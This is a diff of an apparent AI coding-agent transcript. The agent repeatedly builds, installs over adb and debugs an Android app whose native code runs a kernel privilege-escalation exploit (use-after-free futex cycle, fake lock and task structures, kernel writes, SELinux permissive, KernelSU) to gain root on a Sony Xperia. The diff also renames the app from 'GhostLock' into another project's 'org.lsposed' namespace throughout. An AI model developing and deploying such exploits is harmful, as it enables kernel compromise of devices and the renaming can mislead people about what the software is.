+> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-run4-native.log 2>&1; adb -s QV770MFGJ1 shell 'echo SELINUX=$(cat /sys/fs/selinux/enforce 2>&1); echo BOOT=$(getprop ro.boot.bootreason); echo UPTIME=$(cut -d" " -f1 /proc/uptime)' ; wc -l /private/tmp/a301so-run4-native.log; tail -100 /private/tmp/a301so-run4-native.log; fi`
 >
 > </details>
 >
@@ -1415,8 +1415,8 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > <details><summary>Explored 2 files, a search</summary>
 >
 > - Searched for `static .*pi1|thread_[XYZ]|ghost_write_value|pthread_create|k_fake_lock|k_ghost_task|run_exploit|selinux_permissive` in `poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 >
 > </details>
 >
@@ -1431,7 +1431,7 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > - Ran `set -e
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 >
@@ -1439,7 +1439,7 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'cat /sys/fs/selinux/enforce 2>&1; getprop sys.boot_completed'`
+> - Ran `adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'cat /sys/fs/selinux/enforce 2>&1; getprop sys.boot_completed'`
 >
 > </details>
 </details>
@@ -1453,7 +1453,7 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 该版本只建立一次 UAF/PI cycle，后续写入通过同一 waiter 重喷，最后统一清理。不会自动运行。
 
 > 命令w1阶段没开始走第二次就卡住不动了，之前是怎么成功的
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -1462,8 +1462,8 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > <details><summary>Explored 3 files, 3 searches, ran 2 commands</summary>
 >
 > - Ran `set -o pipefail
-> adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-resident-hang.log 2>&1
-> adb -s QV770MFGJ1 shell 'ps -AT -o USER,PID,TID,STAT,CPU,NAME,CMDLINE | grep -E "ghostlock|com.ghostlock"' > /private/tmp/a301so-resident-threads.txt 2>&1 || true
+> adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-resident-hang.log 2>&1
+> adb -s QV770MFGJ1 shell 'ps -AT -o USER,PID,TID,STAT,CPU,NAME,CMDLINE | grep -E "lsprivilege|org.lsposed.lsprivilege"' > /private/tmp/a301so-resident-threads.txt 2>&1 || true
 > wc -l /private/tmp/a301so-resident-hang.log
 > cat /private/tmp/a301so-resident-threads.txt
 > tail -120 /private/tmp/a301so-resident-hang.log`
@@ -1476,7 +1476,7 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > - Read `./src/core/common.h`
 > - Searched for `futex_op` in `util.c`
 > - Read `./src/core/util.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 > - Searched for `futex_raw`
 >
 > </details>
@@ -1494,8 +1494,8 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > for i in $(seq 1 90); do [ "$(adb -s QV770MFGJ1 shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1512,7 +1512,7 @@ SHA-256：`c1f7fe7d4fb2114410d1e00920913851c23d7f22480c65c1c511838b4bfbfcc6`
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug`
-> - Ran `shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 wait-for-device; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'printf "boot="; getprop sys.boot_completed; printf "selinux="; cat /sys/fs/selinux/enforce 2>&1'`
+> - Ran `shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 wait-for-device; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'printf "boot="; getprop sys.boot_completed; printf "selinux="; cat /sys/fs/selinux/enforce 2>&1'`
 >
 > </details>
 </details>
@@ -1530,7 +1530,7 @@ APK SHA-256：
 `d1f63ef71f703997ab8a0652c82a7352732d0870054d4f81ac2b21579c8f885b`
 
 > 执行失败
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -1538,8 +1538,8 @@ APK SHA-256：
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-resident-fail2.log 2>&1
-> adb -s QV770MFGJ1 shell 'echo SELINUX=$(cat /sys/fs/selinux/enforce 2>&1); echo BOOT=$(getprop sys.boot_completed); ps -AT -o USER,PID,TID,STAT,CPU,NAME,CMDLINE | grep -E "libghostlock|com.ghostlock"' > /private/tmp/a301so-resident-fail2-state.txt 2>&1 || true
+> - Ran `adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-resident-fail2.log 2>&1
+> adb -s QV770MFGJ1 shell 'echo SELINUX=$(cat /sys/fs/selinux/enforce 2>&1); echo BOOT=$(getprop sys.boot_completed); ps -AT -o USER,PID,TID,STAT,CPU,NAME,CMDLINE | grep -E "liblsprivilege|org.lsposed.lsprivilege"' > /private/tmp/a301so-resident-fail2-state.txt 2>&1 || true
 > cat /private/tmp/a301so-resident-fail2-state.txt
 > wc -l /private/tmp/a301so-resident-fail2.log
 > cat /private/tmp/a301so-resident-fail2.log`
@@ -1555,8 +1555,8 @@ APK SHA-256：
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1568,7 +1568,7 @@ APK SHA-256：
 `SHA-256: ac8356f711458b4c0281d3ebc97c637f245811df146e8ea8d60cccd7797fd027`
 
 > 一开始是怎么成功的
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 最开始的“成功”分成两次状态叠加：
 
@@ -1583,7 +1583,7 @@ APK SHA-256：
 所以那次证明了 offsets、W2/W3 和 KernelSU 链是正确的，但不能证明旧的多轮 ghost 方法稳定。
 
 > 命令w1阶段没开始走第二次又卡住不动了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -1591,8 +1591,8 @@ APK SHA-256：
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-resident-hang3.log 2>&1
-> pid=$(adb -s QV770MFGJ1 shell pidof libghostlock.so 2>/dev/null | tr -d '\r')
+> - Ran `adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-resident-hang3.log 2>&1
+> pid=$(adb -s QV770MFGJ1 shell pidof liblsprivilege.so 2>/dev/null | tr -d '\r')
 > echo PID=$pid
 > if [ -n "$pid" ]; then adb -s QV770MFGJ1 shell "for t in /proc/$pid/task/*; do echo ===\${t##*/}===; cat \$t/wchan 2>/dev/null; grep -E '^(Name|State|SigBlk|SigCgt)' \$t/status 2>/dev/null; done"; fi
 > wc -l /private/tmp/a301so-resident-hang3.log
@@ -1625,8 +1625,8 @@ APK SHA-256：
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1643,7 +1643,7 @@ APK SHA-256：
 SHA-256：`75ff13d4611e4542f9bdeed25a5cb6673e62e0fc2fe891731c90ce5f28321c1a`
 
 > 又不动了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -1651,8 +1651,8 @@ SHA-256：`75ff13d4611e4542f9bdeed25a5cb6673e62e0fc2fe891731c90ce5f28321c1a`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-resident-hang4.log 2>&1
-> pid=$(adb -s QV770MFGJ1 shell pidof libghostlock.so 2>/dev/null | tr -d '\r')
+> - Ran `adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-resident-hang4.log 2>&1
+> pid=$(adb -s QV770MFGJ1 shell pidof liblsprivilege.so 2>/dev/null | tr -d '\r')
 > echo PID=$pid
 > if [ -n "$pid" ]; then adb -s QV770MFGJ1 shell "for t in /proc/$pid/task/*; do echo ===\${t##*/}===; cat \$t/wchan 2>/dev/null; grep -E '^(Name|State|SigBlk|SigPnd|ShdPnd)' \$t/status 2>/dev/null; done"; fi
 > wc -l /private/tmp/a301so-resident-hang4.log
@@ -1709,8 +1709,8 @@ SHA-256：`75ff13d4611e4542f9bdeed25a5cb6673e62e0fc2fe891731c90ce5f28321c1a`
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1728,7 +1728,7 @@ SHA-256：`75ff13d4611e4542f9bdeed25a5cb6673e62e0fc2fe891731c90ce5f28321c1a`
 SHA-256：`2228440f92d6cd8f39e7e7602ec20a6f73b8cab9b2d54c94893eff82f60e65f9`
 
 > 应用退出，主界面卡住，锁屏后黑屏 无法点亮，应该没关机
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -1736,7 +1736,7 @@ SHA-256：`2228440f92d6cd8f39e7e7602ec20a6f73b8cab9b2d54c94893eff82f60e65f9`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1); echo uptime=$(cut -d" " -f1 /proc/uptime); run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-exec-freeze.log 2>&1; tail -140 /private/tmp/a301so-exec-freeze.log; fi`
+> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1); echo uptime=$(cut -d" " -f1 /proc/uptime); run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-exec-freeze.log 2>&1; tail -140 /private/tmp/a301so-exec-freeze.log; fi`
 >
 > </details>
 >
@@ -1749,7 +1749,7 @@ SHA-256：`2228440f92d6cd8f39e7e7602ec20a6f73b8cab9b2d54c94893eff82f60e65f9`
 > <details><summary>Explored a file, a search</summary>
 >
 > - Read `./src/core/main.c`
-> - Searched for `GHOSTLOCK_(CORE|CONSUMER)|CORE=` in `main.c`
+> - Searched for `LSPRIVILEGE_(CORE|CONSUMER)|CORE=` in `main.c`
 >
 > </details>
 >
@@ -1761,8 +1761,8 @@ SHA-256：`2228440f92d6cd8f39e7e7602ec20a6f73b8cab9b2d54c94893eff82f60e65f9`
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1774,7 +1774,7 @@ SHA-256：`2228440f92d6cd8f39e7e7602ec20a6f73b8cab9b2d54c94893eff82f60e65f9`
 SHA-256：`90c04c00f7dbcb266d91ec2d30e4fd4461118de9f39d70428c4465a12471bb1a`
 
 > 黑屏了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -1782,13 +1782,13 @@ SHA-256：`90c04c00f7dbcb266d91ec2d30e4fd4461118de9f39d70428c4465a12471bb1a`
 >
 > <details><summary>Edited a file, ran 2 commands</summary>
 >
-> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1); run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-final-freeze.log 2>&1; tail -160 /private/tmp/a301so-final-freeze.log; fi`
+> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1); run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-final-freeze.log 2>&1; tail -160 /private/tmp/a301so-final-freeze.log; fi`
 > - Wrote `./src/core/main.c` (+6 -0)
 > - Ran `set -e
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1800,7 +1800,7 @@ SHA-256：`90c04c00f7dbcb266d91ec2d30e4fd4461118de9f39d70428c4465a12471bb1a`
 SHA-256：`966b63f162247d99ba4231d5c8a3d244cbddacca0be0e0a67e19948a74cc5d78`
 
 > 现在好了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -1810,7 +1810,7 @@ SHA-256：`966b63f162247d99ba4231d5c8a3d244cbddacca0be0e0a67e19948a74cc5d78`
 >
 > - Ran `set -e
 > adb -s QV770MFGJ1 wait-for-device
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
 > adb -s QV770MFGJ1 shell 'printf "boot="; getprop sys.boot_completed; printf "selinux="; cat /sys/fs/selinux/enforce 2>&1; printf "kernel="; uname -r'`
 >
 > </details>
@@ -1827,7 +1827,7 @@ SHA-256：`966b63f162247d99ba4231d5c8a3d244cbddacca0be0e0a67e19948a74cc5d78`
 Xperia 5.15 exploit 入口现已默认禁用，不会再次触发冻结；高级解析功能仍可使用。
 
 > 但是目标是通过这个漏洞在xperia1v上获取root
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -1850,7 +1850,7 @@ Xperia 5.15 exploit 入口现已默认禁用，不会再次触发冻结；高级
 >   cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- "$d/boot_X-FLASH-ALL-25B1.sin" z_pagemap_global
 > done`
 >
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt` (+2 -1)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt` (+2 -1)
 > - Wrote `./src/core/main.c` (+2 -1)
 > - Wrote `./src/core/offsets_json.c` (+1 -0)
 > - Wrote `./src/kernels/5.15.149-android13-8-00014-gc9d85e7bb1b8-ab12401371/offsets.h` (+1 -0)
@@ -1873,7 +1873,7 @@ Xperia 5.15 exploit 入口现已默认禁用，不会再次触发冻结；高级
 这些值已加入 profile、`offsets.json` 解析及校验。下一版将按参考实现使用该固定 BSS 构造 fake lock/task，完成 W1、W2、W3 后安全拆除，再解除默认执行禁用。
 
 > 部署测试
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -1901,8 +1901,8 @@ Xperia 5.15 exploit 入口现已默认禁用，不会再次触发冻结；高级
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
 > cargo test --manifest-path tools/extract_rs/Cargo.toml
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 </details>
@@ -1920,7 +1920,7 @@ APK SHA-256：
 `4676b82a39e9befa1f35a6347fc6bfa851075f63f0bc2f257bf0742ac856df9d`
 
 > 又卡住不动了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>6 previous messages</summary>
 
@@ -1928,8 +1928,8 @@ APK SHA-256：
 >
 > <details><summary>Explored a file, a search, ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-bss-hang.log 2>&1
-> pid=$(adb -s QV770MFGJ1 shell pidof libghostlock.so 2>/dev/null | tr -d '\r')
+> - Ran `adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-bss-hang.log 2>&1
+> pid=$(adb -s QV770MFGJ1 shell pidof liblsprivilege.so 2>/dev/null | tr -d '\r')
 > echo PID=$pid
 > if [ -n "$pid" ]; then adb -s QV770MFGJ1 shell "for t in /proc/$pid/task/*; do echo ===\${t##*/}===; cat \$t/wchan 2>/dev/null; grep -E '^(Name|State|SigBlk|SigPnd)' \$t/status 2>/dev/null; done"; fi
 > wc -l /private/tmp/a301so-bss-hang.log
@@ -1960,8 +1960,8 @@ APK SHA-256：
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 >
@@ -1969,7 +1969,7 @@ APK SHA-256：
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 wait-for-device; for i in $(seq 1 90); do [ "$(adb -s QV770MFGJ1 shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1)'`
+> - Ran `adb -s QV770MFGJ1 wait-for-device; for i in $(seq 1 90); do [ "$(adb -s QV770MFGJ1 shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1)'`
 >
 > </details>
 </details>
@@ -1985,7 +1985,7 @@ APK SHA-256：
 SHA-256：`289aa981c04f91d4868976eb21d0c69ad7626d440dd9839402d0d1c5e01cd9fb`
 
 > 又卡住了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>2 previous messages</summary>
 
@@ -1993,7 +1993,7 @@ SHA-256：`289aa981c04f91d4868976eb21d0c69ad7626d440dd9839402d0d1c5e01cd9fb`
 >
 > <details><summary>Edited a file, ran 4 commands</summary>
 >
-> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log' > /private/tmp/a301so-bss-correct-hang.log 2>&1; pid=$(adb -s QV770MFGJ1 shell pidof libghostlock.so 2>/dev/null | tr -d '\r'); echo PID=$pid; tail -100 /private/tmp/a301so-bss-correct-hang.log; fi`
+> - Ran `date; adb devices -l; if adb -s QV770MFGJ1 get-state >/dev/null 2>&1; then adb -s QV770MFGJ1 shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log' > /private/tmp/a301so-bss-correct-hang.log 2>&1; pid=$(adb -s QV770MFGJ1 shell pidof liblsprivilege.so 2>/dev/null | tr -d '\r'); echo PID=$pid; tail -100 /private/tmp/a301so-bss-correct-hang.log; fi`
 > - Wrote `./src/core/main.c` (+5 -0)
 > - Ran `adb -s QV770MFGJ1 reboot`
 > - Ran `set -e
@@ -2002,9 +2002,9 @@ SHA-256：`289aa981c04f91d4868976eb21d0c69ad7626d440dd9839402d0d1c5e01cd9fb`
 > ./gradlew --stop >/dev/null 2>&1 || true
 > RUSTBIN=$(dirname "$(rustup which cargo)")
 > PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache clean :app:assembleDebug
-> shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
-> - Ran `adb -s QV770MFGJ1 wait-for-device; for i in $(seq 1 90); do [ "$(adb -s QV770MFGJ1 shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1)'`
+> shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `adb -s QV770MFGJ1 wait-for-device; for i in $(seq 1 90); do [ "$(adb -s QV770MFGJ1 shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done; adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; adb -s QV770MFGJ1 shell 'echo boot=$(getprop sys.boot_completed); echo selinux=$(cat /sys/fs/selinux/enforce 2>&1)'`
 >
 > </details>
 </details>
